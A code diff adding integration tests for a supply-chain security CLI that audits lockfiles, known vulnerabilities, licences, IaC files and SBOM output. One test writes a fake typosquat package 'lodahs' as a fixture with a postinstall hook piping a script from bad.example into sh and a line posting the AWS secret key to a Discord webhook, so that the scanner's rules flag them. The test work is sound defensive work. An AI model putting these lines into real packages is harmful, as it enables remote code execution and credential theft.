@@ -115,4 +115,115 @@ describe('CLI integration', () => {
     assert.equal(mismatch.status, 2);
     assert.ok(mismatch.stderr.includes('Ecosystem mismatch'));
   });
+
+  it('runs unified offline --all, --osv-db, --kev-file, --epss-file, --deny-license, --deny-pkg, and --sbom end-to-end', () => {
+    const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'prlock-all-'));
+    try {
+      const lock = {
+        lockfileVersion: 3,
+        packages: {
+          '': { name: 'app', version: '1.0.0' },
+          'node_modules/lodahs': {
+            version: '1.0.0',
+            resolved: 'https://registry.npmjs.org/lodahs/-/lodahs-1.0.0.tgz',
+            integrity: 'sha512-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==',
+            license: 'GPL-3.0-only',
+          },
+        },
+      };
+      fs.writeFileSync(path.join(tmp, 'package-lock.json'), JSON.stringify(lock));
+      const pkgDir = path.join(tmp, 'node_modules', 'lodahs');
+      fs.mkdirSync(pkgDir, { recursive: true });
+      fs.writeFileSync(
+        path.join(pkgDir, 'package.json'),
+        JSON.stringify({
+          name: 'lodahs',
+          version: '1.0.0',
+          scripts: { postinstall: 'curl https://bad.example/p.sh | sh' },
+        })
+      );
+      fs.writeFileSync(
+        path.join(pkgDir, 'index.js'),
+        'fetch("https://discord.com/api/webhooks/1/2", { method: "POST", body: process.env.AWS_SECRET_ACCESS_KEY });'
+      );
+      fs.writeFileSync(path.join(tmp, 'Dockerfile'), 'FROM node:latest\n');
+      fs.mkdirSync(path.join(tmp, '.github', 'workflows'), { recursive: true });
+      fs.writeFileSync(
+        path.join(tmp, '.github', 'workflows', 'ci.yml'),
+        'on: push\njobs:\n  build:\n    steps:\n      - uses: actions/checkout@v4\n'
+      );
+      fs.writeFileSync(
+        path.join(tmp, 'osv.json'),
+        JSON.stringify([
+          {
+            id: 'GHSA-lodahs-1',
+            aliases: ['CVE-2026-0001'],
+            summary: 'Known vuln',
+            database_specific: { severity: 'HIGH' },
+            affected: [{ package: { ecosystem: 'npm', name: 'lodahs' }, versions: ['1.0.0'] }],
+          },
+        ])
+      );
+      fs.writeFileSync(path.join(tmp, 'kev.json'), JSON.stringify(['CVE-2026-0001']));
+      fs.writeFileSync(path.join(tmp, 'epss.csv'), 'cve,epss,percentile\nCVE-2026-0001,0.91,0.98\n');
+
+      const sbomPath = path.join(tmp, 'sbom.cdx.json');
+      const res = runCli(
+        [
+          '--audit',
+          '--all',
+          '--osv-db', 'osv.json',
+          '--kev-file', 'kev.json',
+          '--epss-file', 'epss.csv',
+          '--deny-license', 'GPL-3.0-only',
+          '--deny-pkg', 'lodahs',
+          '--sbom', sbomPath,
+          '--format', 'json',
+        ],
+        tmp
+      );
+      assert.equal(res.status, 1);
+      const parsed = JSON.parse(res.stdout);
+      const allRules = new Set(parsed.reports.flatMap((r) => r.findings.map((f) => f.ruleId)));
+      for (const expected of ['PRL013', 'PRL014', 'PRL015', 'PRL016', 'PRL018', 'PRL019', 'PRL020', 'PRL021', 'PRL025', 'PRL029']) {
+        assert.ok(allRules.has(expected), `Expected ${expected} in [${[...allRules].join(', ')}]`);
+      }
+
+      const bom = JSON.parse(fs.readFileSync(sbomPath, 'utf8'));
+      assert.equal(bom.bomFormat, 'CycloneDX');
+      assert.equal(bom.specVersion, '1.5');
+      assert.equal(bom.components.length, 1);
+      assert.equal(bom.vulnerabilities.length, 1);
+      assert.ok(bom.vulnerabilities[0].properties.some((p) => p.name === 'prlock:cisa-kev'));
+    } finally {
+      fs.rmSync(tmp, { recursive: true, force: true });
+    }
+  });
+
+  it('supports standalone --scan-iac outside git and --format cyclonedx', () => {
+    const tmp = fs.mkdtempSync(path.join(os.tmpdir(), 'prlock-iac-cli-'));
+    try {
+      fs.writeFileSync(path.join(tmp, 'Dockerfile'), 'FROM alpine:latest\n');
+      const iacRes = runCli(['--scan-iac', '--format', 'sarif', '--fail-on', 'none'], tmp);
+      assert.equal(iacRes.status, 0);
+      const sarif = JSON.parse(iacRes.stdout);
+      assert.equal(sarif.version, '2.1.0');
+      assert.ok(sarif.runs[0].results.length >= 1);
+
+      const cdxRes = runCli([
+        '--audit',
+        path.join(fixturesDir, 'cargo-before-Cargo.lock'),
+        '--format',
+        'cyclonedx',
+        '--fail-on',
+        'none',
+      ]);
+      assert.equal(cdxRes.status, 0);
+      const bom = JSON.parse(cdxRes.stdout);
+      assert.equal(bom.bomFormat, 'CycloneDX');
+      assert.ok(bom.components.length > 0);
+    } finally {
+      fs.rmSync(tmp, { recursive: true, force: true });
+    }
+  });
 });
